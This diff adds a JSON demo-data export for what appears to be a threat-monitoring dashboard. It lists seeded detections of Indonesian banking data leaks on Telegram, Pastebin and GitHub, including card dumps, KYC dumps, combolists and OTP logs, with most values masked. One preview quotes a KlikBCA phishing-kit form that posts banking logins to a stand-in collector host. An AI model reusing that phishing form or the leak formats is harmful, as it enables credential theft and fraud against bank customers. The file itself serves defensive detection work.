@@ -1,0 +1,679 @@
+{
+  "_generated_by": "backend/scripts/export_demo_data.py — do not edit by hand",
+  "_note": "Scores, severities and entities are computed by app.pipeline.classify, the same path the live collectors use. Values are masked at detection time. MTTD is absent because seeded rows have no real publication time.",
+  "_skipped": [
+    "https://www.google.com/search?q=shopeepay+breach+2026",
+    "https://pastebin.com/Qr5sTu67",
+    "https://www.google.com/search?q=bukopin+data+leak+2023"
+  ],
+  "threats": [
+    {
+      "src": "TELEGRAM",
+      "url": "https://t.me/cc_dump_indo/1547",
+      "score": 100,
+      "sev": "CRITICAL",
+      "status": "VERIFIED",
+      "tags": [
+        "BRI"
+      ],
+      "h": 6,
+      "preview": "MEGA DUMP - 240.000 kartu kredit nasabah BRI\nFormat: CC|EXP|CVV|NAMA|ALAMAT|NO_HP\n405290******0000|12/27|***|BUDI SANTOSO|JL SUDIRMAN 45 JAKARTA|0812****7890\n405290******0018|03/28|***|SITI RAHAYU|JL ...",
+      "factors": [
+        "CREDIT_CARDx3",
+        "CVVx3",
+        "BANK_NAMEx1",
+        "BANKING_KEYWORDx3",
+        "volume_massive (240247 records)",
+        "source_telegram (x1.2)"
+      ],
+      "ents": [
+        {
+          "type": "CREDIT_CARD",
+          "value": "405290******0000",
+          "confidence": 0.95
+        },
+        {
+          "type": "CREDIT_CARD",
+          "value": "405290******0018",
+          "confidence": 0.95
+        },
+        {
+          "type": "CREDIT_CARD",
+          "value": "405290******0026",
+          "confidence": 0.95
+        },
+        {
+          "type": "CVV",
+          "value": "***",
+          "confidence": 0.9
+        },
+        {
+          "type": "CVV",
+          "value": "***",
+          "confidence": 0.9
+        },
+        {
+          "type": "CVV",
+          "value": "***",
+          "confidence": 0.9
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "BRI",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "DUMP",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "kartu kredit",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "carding",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "TELEGRAM",
+      "url": "https://t.me/findata_id/3201",
+      "score": 100,
+      "sev": "CRITICAL",
+      "status": "NEW",
+      "tags": [
+        "SHOPEEPAY",
+        "OVO",
+        "GOPAY"
+      ],
+      "h": 3,
+      "preview": "KYC DUMP E-WALLET INDONESIA\n89.000 record: NIK + Selfie + No HP + Alamat\nPlatform: DANA, OVO, GoPay, ShopeePay\nNIK: 3201 •••• •••• 0001 | Nama: Ahmad Fauzi | HP: 0812****7890 | Selfie: [img]\nNIK: 3573...",
+      "factors": [
+        "NIKx3",
+        "BANK_NAMEx3",
+        "BANKING_KEYWORDx1",
+        "volume_extreme (89247 records)",
+        "source_telegram (x1.2)"
+      ],
+      "ents": [
+        {
+          "type": "NIK",
+          "value": "320101**********",
+          "confidence": 0.9
+        },
+        {
+          "type": "NIK",
+          "value": "357301**********",
+          "confidence": 0.9
+        },
+        {
+          "type": "NIK",
+          "value": "317502**********",
+          "confidence": 0.9
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "OVO",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "GoPay",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "ShopeePay",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "DUMP",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "PASTE",
+      "url": "https://pastebin.com/Xk9mNp4R",
+      "score": 100,
+      "sev": "CRITICAL",
+      "status": "NEW",
+      "tags": [
+        "BCA",
+        "MANDIRI",
+        "BNI"
+      ],
+      "h": 12,
+      "preview": "=== COMBOLIST BANKING INDONESIA 2026 ===\n12.450 akun internet banking verified\nBank: BCA, Mandiri, BNI\nFormat: email|password|bank|last_login\nu***@gmail.com|[TERSEMBUNYI]|BCA|2026-03-15\na***@company.c...",
+      "factors": [
+        "CREDENTIALx3",
+        "BANK_NAMEx3",
+        "BANKING_KEYWORDx2",
+        "volume_extreme (12450 records)"
+      ],
+      "ents": [
+        {
+          "type": "CREDENTIAL",
+          "value": "user=u***@gmail.com pass=***",
+          "confidence": 0.85
+        },
+        {
+          "type": "CREDENTIAL",
+          "value": "user=a***@company.co.id pass=***",
+          "confidence": 0.85
+        },
+        {
+          "type": "CREDENTIAL",
+          "value": "user=f***@corp.id pass=***",
+          "confidence": 0.85
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "BCA",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "Mandiri",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "BNI",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "COMBOLIST",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "internet banking",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "PASTE",
+      "url": "https://pastebin.com/Yz7bWq2K",
+      "score": 61,
+      "sev": "HIGH",
+      "status": "VERIFIED",
+      "tags": [],
+      "h": 18,
+      "preview": "NPWP Dump - 3.200 Wajib Pajak Indonesia\nNPWP: 01.234.567.8-901.234 | PT Sejahtera Abadi | Jakarta\nNPWP: 02.345.678.9-012.345 | CV Maju Bersama | Surabaya\nNPWP: 03.456.789.0-123.456 | Yayasan Peduli | ...",
+      "factors": [
+        "NPWPx3",
+        "BANKING_KEYWORDx1",
+        "volume_high (3197 records)"
+      ],
+      "ents": [
+        {
+          "type": "NPWP",
+          "value": "01.234.567.8-901.234",
+          "confidence": 0.6
+        },
+        {
+          "type": "NPWP",
+          "value": "02.345.678.9-012.345",
+          "confidence": 0.9
+        },
+        {
+          "type": "NPWP",
+          "value": "03.456.789.0-123.456",
+          "confidence": 0.6
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "Dump",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "TELEGRAM",
+      "url": "https://t.me/bank_leak_idn/892",
+      "score": 90,
+      "sev": "CRITICAL",
+      "status": "NEW",
+      "tags": [
+        "BSI",
+        "BTN"
+      ],
+      "h": 8,
+      "preview": "Nomor rekening BSI & BTN - 5.400 account\nRek BSI: 7001234567890 | Saldo: Rp 45.000.000 | Nama: Hasan\nRek BTN: 0012345678901 | Saldo: Rp 12.500.000 | Nama: Fatimah\nInclude mutasi 6 bulan terakhir.\nDM f...",
+      "factors": [
+        "ACCOUNT_NUMBERx2",
+        "BANK_NAMEx2",
+        "BANKING_KEYWORDx3",
+        "volume_high (5400 records)",
+        "source_telegram (x1.2)"
+      ],
+      "ents": [
+        {
+          "type": "ACCOUNT_NUMBER",
+          "value": "700*******890",
+          "confidence": 0.8
+        },
+        {
+          "type": "ACCOUNT_NUMBER",
+          "value": "001*******901",
+          "confidence": 0.6
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "BSI",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "BTN",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "rekening",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "Saldo",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "mutasi",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "GITHUB",
+      "url": "https://github.com/threat-actor/phish-bca/blob/main/index.html",
+      "score": 8,
+      "sev": "LOW",
+      "status": "VERIFIED",
+      "tags": [
+        "BCA"
+      ],
+      "h": 24,
+      "preview": "<!-- Phishing Kit BCA KlikBCA -->\n<title>KlikBCA - Internet Banking</title>\n<form action='https://evil-collect.xyz/grab.php' method='POST'>\n  <input name='user_id' placeholder='User ID BCA'>\n  <input ...",
+      "factors": [
+        "BANK_NAMEx1",
+        "BANKING_KEYWORDx4",
+        "source_github (x0.8)"
+      ],
+      "ents": [
+        {
+          "type": "BANK_NAME",
+          "value": "BCA",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "Internet Banking",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "pin",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "otp",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "Kode OTP",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "PASTE",
+      "url": "https://pastebin.com/Mn0pQr34",
+      "score": 11,
+      "sev": "LOW",
+      "status": "NEW",
+      "tags": [
+        "CIMB",
+        "CIMB NIAGA",
+        "PERMATA"
+      ],
+      "h": 15,
+      "preview": "OTP Intercept Log - Permata & CIMB Niaga\nNasabah: +628******7890 | OTP: [TERSEMBUNYI] | Bank: Permata | Time: 2026-03-17 14:23\nNasabah: +628******1234 | OTP: [TERSEMBUNYI] | Bank: CIMB | Time: 2026-03...",
+      "factors": [
+        "BANK_NAMEx3",
+        "BANKING_KEYWORDx1"
+      ],
+      "ents": [
+        {
+          "type": "BANK_NAME",
+          "value": "CIMB Niaga",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "Permata",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "CIMB",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "OTP",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "PASTE",
+      "url": "https://pastebin.com/Ab3cDe45",
+      "score": 79,
+      "sev": "HIGH",
+      "status": "NEW",
+      "tags": [
+        "BRI"
+      ],
+      "h": 40,
+      "preview": "Small leak - 120 akun m-banking BRI\n0812****7890|[TERSEMBUNYI]|BRI\n0812****5432|[TERSEMBUNYI]|BRI\nBatch kecil, mungkin dari phishing lokal.",
+      "factors": [
+        "CREDENTIALx2",
+        "BANK_NAMEx1",
+        "BANKING_KEYWORDx2",
+        "volume_moderate (120 records)"
+      ],
+      "ents": [
+        {
+          "type": "CREDENTIAL",
+          "value": "user=0812****7890 pass=***",
+          "confidence": 0.85
+        },
+        {
+          "type": "CREDENTIAL",
+          "value": "user=0812****5432 pass=***",
+          "confidence": 0.85
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "BRI",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "leak",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "m-banking",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "GITHUB",
+      "url": "https://github.com/intern2026/tugas-akhir/blob/main/.env.production",
+      "score": 2,
+      "sev": "LOW",
+      "status": "MITIGATED",
+      "tags": [
+        "MANDIRI"
+      ],
+      "h": 72,
+      "preview": "# Accidentally committed production credentials\nMANDIRI_API_KEY: [TERSEMBUNYI]\nMANDIRI_SECRET: [TERSEMBUNYI]\nDB_URL=postgres://mandiri_admin:[TERSEMBUNYI]@db.mandiri-api.co.id/production",
+      "factors": [
+        "BANK_NAMEx1",
+        "source_github (x0.8)"
+      ],
+      "ents": [
+        {
+          "type": "BANK_NAME",
+          "value": "mandiri",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "TELEGRAM",
+      "url": "https://t.me/indo_leak_alert/1305",
+      "score": 12,
+      "sev": "LOW",
+      "status": "NEW",
+      "tags": [
+        "DANAMON"
+      ],
+      "h": 10,
+      "preview": "Jual data mutasi rekening Danamon 2025-2026\n800 record, include nama, no rek, saldo terakhir\nDM for sample. Harga nego.",
+      "factors": [
+        "BANK_NAMEx1",
+        "BANKING_KEYWORDx3",
+        "volume_moderate (800 records)",
+        "source_telegram (x1.2)"
+      ],
+      "ents": [
+        {
+          "type": "BANK_NAME",
+          "value": "Danamon",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "mutasi",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "rekening",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "saldo",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "GITHUB",
+      "url": "https://github.com/dev-test/project/blob/main/test_data.csv",
+      "score": 37,
+      "sev": "MEDIUM",
+      "status": "MITIGATED",
+      "tags": [],
+      "h": 96,
+      "preview": "nama,nik,no_rekening_bni,saldo\nAhmad Wijaya,3201 •••• •••• 0001,0091234567890,15000000\nSiti Nurhaliza,3573 •••• •••• 0002,0181234567890,8500000\nCommitted by intern, contains real customer data.",
+      "factors": [
+        "NIKx2",
+        "BANKING_KEYWORDx1",
+        "source_github (x0.8)"
+      ],
+      "ents": [
+        {
+          "type": "NIK",
+          "value": "320101**********",
+          "confidence": 0.9
+        },
+        {
+          "type": "NIK",
+          "value": "357301**********",
+          "confidence": 0.9
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "saldo",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "PASTE",
+      "url": "https://pastebin.com/Fg6hIj78",
+      "score": 28,
+      "sev": "LOW",
+      "status": "NEW",
+      "tags": [],
+      "h": 55,
+      "preview": "Data NPWP perusahaan Jakarta 2026\nNPWP: 04.567.890.1-234.567 | PT Makmur Jaya | Senen\nNPWP: 05.678.901.2-345.678 | CV Berkah Abadi | Menteng\n300 record total.",
+      "factors": [
+        "NPWPx2",
+        "volume_moderate (300 records)"
+      ],
+      "ents": [
+        {
+          "type": "NPWP",
+          "value": "04.567.890.1-234.567",
+          "confidence": 0.6
+        },
+        {
+          "type": "NPWP",
+          "value": "05.678.901.2-345.678",
+          "confidence": 0.6
+        }
+      ]
+    },
+    {
+      "src": "GITHUB",
+      "url": "https://github.com/random/backup/blob/main/db_dump.sql",
+      "score": 38,
+      "sev": "MEDIUM",
+      "status": "NEW",
+      "tags": [
+        "BCA"
+      ],
+      "h": 120,
+      "preview": "-- Database dump from staging server\nINSERT INTO nasabah VALUES ('BCA', '0121234567890', 'Andi Wijaya', '3201 •••• •••• 0001', 25000000);\nINSERT INTO nasabah VALUES ('BCA', '0131234567890', 'Dewi Sari...",
+      "factors": [
+        "NIKx2",
+        "BANK_NAMEx1",
+        "BANKING_KEYWORDx1",
+        "volume_moderate (450 records)",
+        "source_github (x0.8)"
+      ],
+      "ents": [
+        {
+          "type": "NIK",
+          "value": "320101**********",
+          "confidence": 0.7
+        },
+        {
+          "type": "NIK",
+          "value": "357301**********",
+          "confidence": 0.7
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "BCA",
+          "confidence": 1.0
+        },
+        {
+          "type": "BANKING_KEYWORD",
+          "value": "dump",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "TELEGRAM",
+      "url": "https://t.me/cc_dump_indo/1120",
+      "score": 100,
+      "sev": "CRITICAL",
+      "status": "NEW",
+      "tags": [
+        "MEGA"
+      ],
+      "h": 28,
+      "preview": "CC Mega Bank - small batch\n426504******0008|01/28|***|RUDI HERMAWAN|JAKARTA\n426505******0007|05/28|***|ANA SUSANTI|BEKASI\n50 kartu, tested 70% live.",
+      "factors": [
+        "CREDIT_CARDx2",
+        "CVVx2",
+        "BANK_NAMEx1",
+        "source_telegram (x1.2)"
+      ],
+      "ents": [
+        {
+          "type": "CREDIT_CARD",
+          "value": "426504******0008",
+          "confidence": 0.95
+        },
+        {
+          "type": "CREDIT_CARD",
+          "value": "426505******0007",
+          "confidence": 0.95
+        },
+        {
+          "type": "CVV",
+          "value": "***",
+          "confidence": 0.9
+        },
+        {
+          "type": "CVV",
+          "value": "***",
+          "confidence": 0.9
+        },
+        {
+          "type": "BANK_NAME",
+          "value": "Mega",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "TELEGRAM",
+      "url": "https://t.me/findata_id/2890",
+      "score": 3,
+      "sev": "LOW",
+      "status": "FALSE_POSITIVE",
+      "tags": [
+        "BANK JAGO"
+      ],
+      "h": 480,
+      "preview": "Re-share dari 2024: data lama nasabah Bank Jago\nSudah expired, kebanyakan akun sudah ditutup.\nPosting ulang dari channel lain.",
+      "factors": [
+        "BANK_NAMEx1",
+        "source_telegram (x1.2)"
+      ],
+      "ents": [
+        {
+          "type": "BANK_NAME",
+          "value": "Bank Jago",
+          "confidence": 1.0
+        }
+      ]
+    },
+    {
+      "src": "TELEGRAM",
+      "url": "https://t.me/indo_leak_alert/980",
+      "score": 3,
+      "sev": "LOW",
+      "status": "NEW",
+      "tags": [
+        "JENIUS"
+      ],
+      "h": 200,
+      "preview": "Ada yang punya data Jenius?\nSaya cari buat riset kampus.\nBukan untuk tujuan jahat, hanya research.",
+      "factors": [
+        "BANK_NAMEx1",
+        "source_telegram (x1.2)"
+      ],
+      "ents": [
+        {
+          "type": "BANK_NAME",
+          "value": "Jenius",
+          "confidence": 1.0
+        }
+      ]
+    }
+  ]
+}
